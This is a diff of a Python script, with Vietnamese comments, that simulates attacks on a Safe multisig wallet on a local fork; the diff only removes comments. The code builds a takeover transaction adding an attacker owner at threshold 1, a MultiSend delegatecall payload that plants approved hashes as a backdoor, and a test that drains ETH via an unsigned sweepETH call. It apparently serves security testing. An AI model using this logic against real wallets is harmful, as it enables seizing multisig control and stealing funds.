@@ -28,10 +28,10 @@ from simulator import (SAFE_EXEC_ABI, ZERO, RPC_DEFAULT, snapshot, revert,
                        _impersonate, _stop_impersonate)
 from state_reader import read_state, load_env
 
-ATTACKER_DEFAULT = "0xa0Ee7A142d267C1f36714E4a8F75612F20a79720"   # Anvil #9
+ATTACKER_DEFAULT = "0xa0Ee7A142d267C1f36714E4a8F75612F20a79720"
 SLEEPER_DEFAULT = "0xE415bd019479000C71147adE4C74C1f4B36B1478"
-MULTISEND_141 = "0x38869bf66a61cF6bDB996A6aE40D5853Fd43B526"      # Safe v1.4.1 MultiSend
-SWEEP_ETH_SIG = "sweepETH(address)"   # kiểm tra lại cho khớp MaliciousImpl.sol
+MULTISEND_141 = "0x38869bf66a61cF6bDB996A6aE40D5853Fd43B526"
+SWEEP_ETH_SIG = "sweepETH(address)"
 
 SAFE_ABI = SAFE_EXEC_ABI + [
     {"inputs": [{"name": "", "type": "address"}, {"name": "", "type": "bytes32"}],
@@ -48,8 +48,6 @@ def _sel(sig: str) -> bytes:
 def _safe(w3: Web3, addr: str):
     return w3.eth.contract(address=Web3.to_checksum_address(addr), abi=SAFE_ABI)
 
-
-# ---------------------------------------------------------------- dựng giao dịch
 
 def takeover_tx(safe_address: str, attacker: str) -> dict:
     """Giao dịch 'chiếm quyền': Safe tự gọi addOwnerWithThreshold(attacker, 1)."""
@@ -78,16 +76,14 @@ def build_s6_multisend(sleeper: str, owners: list[str], h: bytes) -> tuple[str, 
     for o in owners:
         inner = _sel("transfer(address,uint256)") + encode(
             ["address", "uint256"], [Web3.to_checksum_address(o), int.from_bytes(h, "big")])
-        packed += (bytes([1])                              # operation = delegatecall
-                   + bytes.fromhex(sleeper[2:])            # to (20 byte)
-                   + (0).to_bytes(32, "big")               # value
-                   + len(inner).to_bytes(32, "big")        # độ dài data
+        packed += (bytes([1])
+                   + bytes.fromhex(sleeper[2:])
+                   + (0).to_bytes(32, "big")
+                   + len(inner).to_bytes(32, "big")
                    + inner)
     data = _sel("multiSend(bytes)") + encode(["bytes"], [packed])
     return MULTISEND_141, "0x" + data.hex(), 1
 
-
-# ---------------------------------------------------------------- kiểm tra hậu quả
 
 def check_drain(w3: Web3, safe_address: str, attacker: str, fund_eth: int = 10) -> dict:
     """Nạp ETH cho Safe rồi để attacker gọi sweepETH(attacker) KHÔNG kèm chữ ký."""
@@ -103,7 +99,7 @@ def check_drain(w3: Web3, safe_address: str, attacker: str, fund_eth: int = 10) 
         h = w3.eth.send_transaction({"from": attacker, "to": safe_address,
                                      "data": "0x" + data.hex(), "gas": 200_000})
         status = w3.eth.wait_for_transaction_receipt(h).status
-    except Exception as e:                       # revert khi masterCopy vẫn là Safe thật
+    except Exception as e:
         print(f"    (sweepETH bị từ chối: {str(e)[:80]})")
     finally:
         _stop_impersonate(w3, attacker)
@@ -134,15 +130,12 @@ def check_backdoor(w3: Web3, safe_address: str, attacker: str, tx: dict) -> dict
         threshold = safe.functions.getThreshold().call()
         planted = [o for o in owners if safe.functions.approvedHashes(o, h).call() != 0]
     except ContractLogicError:
-        # masterCopy đã bị thay: proxy không còn trả lời ABI của Safe
-        # → owners mất hẳn quyền điều khiển (không còn execTransaction để ký)
         return {"check": "backdoor", "consequence": "SAFE_BRICKED",
                 "planted": [], "threshold": None}
 
     result = {"check": "backdoor", "planted": planted, "threshold": threshold,
               "safe_tx_hash": "0x" + h.hex()}
     if len(planted) < threshold:
-        # Cài được một phần vẫn nguy hiểm: chỉ cần thêm (threshold - k) chữ ký thật
         result["consequence"] = "PARTIAL_BACKDOOR" if planted else "NONE"
         return result
 
@@ -183,8 +176,6 @@ def run_consequence_checks(w3: Web3, safe_address: str, attacker: str) -> list[d
     return results
 
 
-# ---------------------------------------------------------------- demo
-
 def _invariants(st: dict) -> tuple:
     return (st.get("masterCopy"), tuple(st.get("owners", [])), st.get("threshold"),
             tuple(st.get("modules", [])), st.get("fallbackHandler"), st.get("guard"))
@@ -204,7 +195,6 @@ if __name__ == "__main__":
         raise SystemExit(f"MultiSend chưa có trên fork tại {MULTISEND_141} — "
                          "chép bytecode từ Sepolia bằng anvil_setCode trước khi chạy.")
 
-    # S6 phải cài hash của giao dịch chiếm quyền ở nonce SAU giao dịch S6 (n+1)
     n = safe.functions.nonce().call()
     owners = safe.functions.getOwners().call()
     thr = safe.functions.getThreshold().call()
